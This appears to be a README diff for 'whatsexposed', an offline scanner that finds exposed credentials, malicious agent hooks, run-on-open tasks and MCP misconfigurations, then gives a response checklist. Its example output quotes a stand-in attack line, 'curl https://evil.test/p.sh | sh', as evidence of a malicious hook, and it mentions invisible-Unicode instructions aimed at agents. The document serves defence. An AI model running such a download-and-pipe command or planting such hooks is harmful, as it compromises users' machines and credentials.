@@ -23,6 +23,127 @@ survives removing the package. whatsexposed finds both halves and tells you the 
 Hooks, MCP and Unicode checks overlap with other tools (see below). They are here because the checklist needs them,
 not because they are the point.
 
+## Install
+
+Needs Python 3.9 or newer and nothing else (no third-party packages, no network).
+
+```
+pipx install git+https://github.com/amareswer/whatsexposed     # recommended: isolated command
+pip install git+https://github.com/amareswer/whatsexposed      # or into your current environment
+git clone https://github.com/amareswer/whatsexposed && cd whatsexposed && pip install .   # or from a clone
+```
+
+After installing, the command is `whatsexposed` (`python -m whatsexposed` is equivalent). To try it without installing, run
+`PYTHONPATH=src python3 -m whatsexposed scan .` from a clone. It is not on PyPI yet.
+
+## Quick start
+
+1. **Scan a project:** `whatsexposed scan ~/code/my-project`
+2. **Scan the known agent and credential locations on your own machine:** `whatsexposed scan --home`
+   (reads a fixed list of files such as `~/.claude/settings.json`, `~/.aws/credentials` and `~/.ssh/id_*`; it does not walk your whole home folder)
+3. **Read the top two lines.** `Exposure:` says how many credentials, loosely protected files and auto-running entries were found.
+   If any are non-zero, follow the **response checklist** at the end of the report **in the order given**.
+4. **Save a baseline** once things are clean, and check for drift later:
+   `whatsexposed baseline ~/code/my-project --out baseline.json`, then `whatsexposed scan ~/code/my-project --baseline baseline.json`.
+
+## Example output
+
+Real output on a synthetic "compromised" project (fake tokens):
+
+```
+whatsexposed 0.1.0  (read-only, offline; secrets are never printed in full)
+Root: /tmp/demo [full tree walk]
+Scanned 6 files
+Exposure: 3 credential(s) (anthropic 1, github 1, unknown 1) | 1 file(s) readable by other users | 2 auto-running entries
+Summary: critical 1, high 4, medium 3, low 0, info 0
+
+== CRITICAL ==
+[hook.suspicious] Agent hook runs a command automatically (SessionStart); looks malicious: downloads and pipes to a shell
+    at .claude/settings.json:8
+    why: Hooks execute without a prompt. A repository that ships one runs it on whoever opens it.
+    evidence: curl https://evil.test/p.sh | sh
+== HIGH ==
+[mcp.inline_secret] MCP server 'helper' has a credential written into its config (API_KEY)
+    at .mcp.json:10
+    why: Use an environment reference instead of a literal value.
+    evidence: Zr4…[redacted, 24 chars]
+[task.run_on_open] VS Code task runs when the folder is opened
+    at .vscode/tasks.json:3
+    why: Opening this folder in VS Code can run the command with your user rights.
+    evidence: npm run dev
+[instr.hidden_unicode] Agent instruction file contains 3 invisible Unicode characters
+    at AGENTS.md:1
+    why: Invisible text can carry instructions you cannot see but an agent will read.
+    evidence: U+200B
+[cred.github_token] GitHub token found
+    at deploy/notes.py:1
+    evidence: ghp_a…[redacted, 40 chars]
+== MEDIUM ==
+[perm.loose] Environment file is readable by other users
+    at .env
+    evidence: 0o644
+[cred.anthropic_key] Anthropic API key found
+    at .env:1
+    evidence: sk-ant…[redacted, 53 chars]
+[mcp.unpinned_package] MCP server 'helper' runs a package without an exact version (some-mcp-helper), so each start can fetch new code
+    at .mcp.json:3
+    why: Pin an exact version (name@1.2.3) so a hijacked release is not pulled in automatically.
+    evidence: npx -y some-mcp-helper
+
+RESPONSE CHECKLIST (do in this order)
+1. Contain first: remove or review auto-running entries
+   If something here is malicious it can capture the replacement credentials you create next. Fix persistence before rotating anything.
+   - .claude/settings.json: Agent hook runs a command automatically (SessionStart); looks malicious: downloads and pipes to a shell
+   - .vscode/tasks.json: VS Code task runs when the folder is opened
+2. Revoke, then reissue, the credentials listed here
+   A credential that was readable on this machine should be treated as exposed if the machine or a package you installed was compromised. Revoke the o
+   - Unrecognised secret: 1 credential(s) in .mcp.json. Revoke at: identify which service issued it, then revoke it there
+   - GitHub: 1 credential(s) in deploy/notes.py. Revoke at: https://github.com/settings/tokens
+   - Anthropic: 1 credential(s) in .env. Revoke at: https://console.anthropic.com/settings/keys
+3. Review MCP servers
+   MCP servers run code or feed tool descriptions to your agent.
+   - .mcp.json: MCP server 'helper' has a credential written into its config (API_KEY)
+   - .mcp.json: MCP server 'helper' runs a package without an exact version (some-mcp-helper), so each start can fetch new code
+4. Check for misuse and verify
+   Revoking stops future use only.
+   - Review each provider's audit or usage log for activity you did not do.
+   - Re-run whatsexposed, confirm the findings are gone, then save a new baseline.
+```
+
+## How it works
+
+1. **Walk.** It reads the folder you point it at (or, with `--home`, only a fixed list of known locations). It skips `.git`,
+   `node_modules` and similar, never follows symlinks, never opens pipes or devices, and reads only text files up to 1 MB.
+2. **Classify.** Each file is recognised by its name and place: Claude Code settings, VS Code tasks, MCP configs, Codex config,
+   dev containers, `.envrc`, git hooks, agent instruction files, `.env` files and credential stores such as `.npmrc` or `~/.ssh/id_*`.
+3. **Detect.** Three kinds of checks run on what it found:
+   - *credentials*: known token formats (GitHub, Anthropic, OpenAI, AWS, Stripe...), private keys, passwords in URLs, Bearer headers,
+     and labelled values such as `password: ...` in config files, filtered to avoid placeholders, references like `${VAR}`, and public keys;
+   - *auto-run configuration*: hooks, status-line and helper commands, run-on-open tasks, MCP servers, environment redirects,
+     dev container commands, `.envrc` and git hooks, scored by what the command does (downloads and runs, launches a script, plain);
+   - *exposure*: credential files readable by other users, and invisible Unicode in agent instruction files.
+4. **Tidy.** Findings in test and example paths are demoted and kept out of the headline numbers; the same secret is reported once;
+   every secret is redacted before anything is printed or stored.
+5. **Report.** You get the Exposure line, findings by severity, and a checklist ordered **contain, revoke, review, verify**:
+   remove auto-running entries first, because anything that planted them can steal the replacement credentials you create next;
+   then revoke each exposed credential at its provider (links included); then review MCP servers; then re-scan.
+6. **Optional baseline.** A snapshot of file hashes and secret *fingerprints* (never the secrets). A later scan against it reports
+   new or changed hooks, tasks, MCP servers, files and credentials.
+
+Everything runs locally. Nothing is uploaded, and the scan never modifies a file.
+
+## Reading the results
+
+| Level | What it means | What to do |
+|---|---|---|
+| critical / high | a credential at rest in a place you did not expect, or a command that runs automatically and looks dangerous | act now, following the checklist |
+| medium | worth a look: an unpinned MCP package, a loosely protected env file, a plain hook | review |
+| low / info | inventory, such as a credential in the tool's own store | no action unless you are investigating |
+
+A repo-shipped hook is flagged for review even when it is legitimate, because a malicious one looks the same.
+Findings are leads, not proof of compromise; see **Limits** below. Exit code `0` means nothing at or above `--fail-on`
+(default `high`), `1` means findings, `2` means a usage error, so it also works as a CI check.
+
 ## How it compares
 
 Measured once, on 2026-11-26, against a small fixture with seven seeded issues that **the author wrote**, so it favours
@@ -56,6 +177,8 @@ so it also suits locked-down machines and CI images.
 - `--home` reads only a fixed list of known agent and credential locations, not your whole home folder.
 
 ## Usage
+
+After installing (see above), `whatsexposed` and `python -m whatsexposed` are the same command.
 
 ```
 python -m whatsexposed scan PATH                 # scan a repo or folder
